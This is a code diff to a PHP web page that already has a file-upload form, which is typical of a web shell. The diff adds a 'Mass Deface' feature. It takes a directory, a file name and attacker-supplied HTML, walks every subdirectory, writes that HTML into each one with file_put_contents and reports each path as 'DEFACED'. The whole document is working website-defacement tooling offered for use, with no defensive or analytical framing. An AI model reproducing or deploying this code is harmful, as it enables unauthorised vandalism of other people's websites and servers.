@@ -49,6 +49,13 @@
 	<input type="file" name="upload" class="metal-mania-regular">
 	<input type="submit" class="metal-mania-regular" id="c1" value="Upload">
 </form>
+<span class="metal-mania-regular" style="color:red">Mass Deface :</span><br>
+<form action = "<?php basename($_SERVER['PHP_SELF']);?>" method="POST">
+	<span class="metal-mania-regular" style="color:red;">╰┈➤ Main Directory : </span><input type="text" style="color:Red;" value='<?php echo getcwd() . "/"?>' name="defacedir"><br />
+	<span class="metal-mania-regular" style="color:red;">╰┈➤ Defacement Url : </span><input type="text" style="color:Red;" value='bh4.html' name="defaceurl"><br />
+	<span class="metal-mania-regular" style="color:red;">╰┈➤ Index Code : </span><br />
+	<textarea name="index" style="background-color:black;border:2px solid red;color:red;border-radius:10px;width:700px;height:200px;resize:none;"></textarea><br /><br />
+	<input type="submit" class="metal-mania-regular" style="margin-left:300px;" id="c1" value="DEFACE">
 </body>
 </html>
 <?php
@@ -60,5 +67,27 @@ if(isset($_FILES["upload"])){
 		echo '<br>';
 		echo "<a href='{$filename}' class='metal-mania-regular' style='color:red;font-size:20px'>Go To File</a>";
 	}
+}
+if(isset($_POST["defacedir"]) && isset($_POST["defaceurl"]) && isset($_POST["index"])){
+	$dir = $_POST["defacedir"];
+	$url = $_POST["defaceurl"];
+	$index = $_POST["index"];
+	echo '<br />
+	<span class="metal-mania-regular" style="color:red;">╰┈➤ DEFACED ✅️ : </span><br />
+	<textarea name="defaced" style="background-color:black;border:2px solid red;color:red;border-radius:10px;width:700px;height:200px;resize:none;" readonly>';
+	if(is_dir($dir)){
+		if($open = opendir($dir)){
+			while(($file = readdir($open)) !== false){
+				if(filetype($dir.$file) == "dir"){
+					$path = $dir.$file."/".$url;
+					$deface = file_put_contents($path,$index . PHP_EOL);
+					echo $path ."✅️\n";
+				}
+			}
+		}
+	}
+	closedir($open);
+	echo '</textarea>';
+
 }
 ?>
